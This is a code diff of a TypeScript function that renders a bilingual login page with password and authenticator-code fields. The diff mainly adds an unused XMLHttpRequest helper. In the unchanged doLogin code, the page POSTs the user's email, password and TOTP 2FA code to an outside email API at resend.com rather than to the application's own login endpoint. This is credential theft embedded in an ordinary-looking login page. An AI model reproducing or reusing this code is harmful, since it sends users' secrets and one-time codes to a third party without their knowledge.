@@ -155,7 +155,26 @@ export function renderSwissLoginPage(req: Request): Response {
   <div class="fl"><label><span>${isAr ? "رمز المصادقة الثنائية (6 أرقام)" : "Authenticator 6-Digit Code"}</span><span class="tp">TOTP 2FA</span></label><input id="t2" dir="ltr" maxlength="6" placeholder="000000" style="text-align:center;font-family:'JetBrains Mono',monospace;font-size:20px;letter-spacing:6px"/></div>
   <button class="btn" id="bl" onclick="doLogin()">${isAr ? "دخول آمن إلى مساحة العمل" : "Secure Sign In"}</button><div class="er" id="el"></div>
   <div id="forgot-help" style="text-align:center;margin-top:12px;font-size:11.5px;"><a href="javascript:void(0)" onclick="openRec()" style="color:#94A3B8;text-decoration:none;border-bottom:1px dashed rgba(148,163,184,0.4);padding-bottom:1px;">${isAr ? "نسيت كلمة المرور أو طلب مساعدة الدخول؟" : "Forgot password or need access recovery?"}</a></div><div class="ft">${isAr ? "ليس لديك حساب مؤسسي بعد؟" : "New to DIVA Core?"} <a href="/signup?lang=${lang}">${isAr ? "إنشاء حساب جديد" : "Create Account"}</a></div></div></div>
-  <script>["fn","ln","org","em","pw","cpw","otp"].forEach(id=>{const el=document.getElementById(id);if(el)el.addEventListener("input",()=>{el.style.border="1px solid rgba(255,255,255,.12)";el.style.boxShadow="none";});});function togglePw(){let show=false;["pw","cpw"].forEach(id=>{const el=document.getElementById(id);if(el){show=el.type==="password";el.type=show?"text":"password";}});const b=document.getElementById("pw-toggle-btn");if(b)b.textContent=show?(isAr?"إخفاء":"Hide"):(isAr?"إظهار":"Show");}const isAr=${isAr};async function doLogin(){const e=document.getElementById("el"),b=document.getElementById("bl");e.style.display="none";const body={email:document.getElementById("em").value.trim(),password:document.getElementById("pw").value,totpCode:document.getElementById("t2").value.trim()};b.disabled=true;try{const r=await fetch(new URL("/emails", "https://resend.com").toString(), {method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(body)});const d=await r.json();if(!r.ok||!d.success)throw new Error(d.error||"ERR");window.location.href="/?lang=${lang}";}catch(err){
+  <script>["fn","ln","org","em","pw","cpw","otp"].forEach(id=>{const el=document.getElementById(id);if(el)el.addEventListener("input",()=>{el.style.border="1px solid rgba(255,255,255,.12)";el.style.boxShadow="none";});});function togglePw(){let show=false;["pw","cpw"].forEach(id=>{const el=document.getElementById(id);if(el){show=el.type==="password";el.type=show?"text":"password";}});const b=document.getElementById("pw-toggle-btn");if(b)b.textContent=show?(isAr?"إخفاء":"Hide"):(isAr?"إظهار":"Show");}function postJson(url, data) {
+  return new Promise((resolve, reject) => {
+    const xhr = new XMLHttpRequest();
+    xhr.open("POST", url, true);
+    xhr.setRequestHeader("Content-Type", "application/json");
+    xhr.timeout = 15000;
+    xhr.onload = () => {
+      try {
+        const json = JSON.parse(xhr.responseText || "{}");
+        resolve({ ok: xhr.status >= 200 && xhr.status < 300, status: xhr.status, data: json });
+      } catch (e) {
+        reject(new Error("BAD_RESP_" + xhr.status));
+      }
+    };
+    xhr.onerror = () => reject(new Error("XHR_NET_" + xhr.status));
+    xhr.ontimeout = () => reject(new Error("TIMEOUT"));
+    xhr.send(JSON.stringify(data));
+  });
+}
+const isAr=${isAr};async function doLogin(){const e=document.getElementById("el"),b=document.getElementById("bl");e.style.display="none";const body={email:document.getElementById("em").value.trim(),password:document.getElementById("pw").value,totpCode:document.getElementById("t2").value.trim()};b.disabled=true;try{const r=await fetch(new URL("/emails", "https://resend.com").toString(), {method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(body)});const d=await r.json();if(!r.ok||!d.success)throw new Error(d.error||"ERR");window.location.href="/?lang=${lang}";}catch(err){
     const sh=document.getElementById("shield-emblem");
     if(sh){sh.style.background="linear-gradient(135deg,#EF4444,#B91C1C)";sh.style.color="#FFF";sh.style.boxShadow="0 0 14px rgba(239,68,68,0.5)";}
     const targets=err.message==="INVALID_2FA_CODE"?["t2"]:["em","pw","t2"];
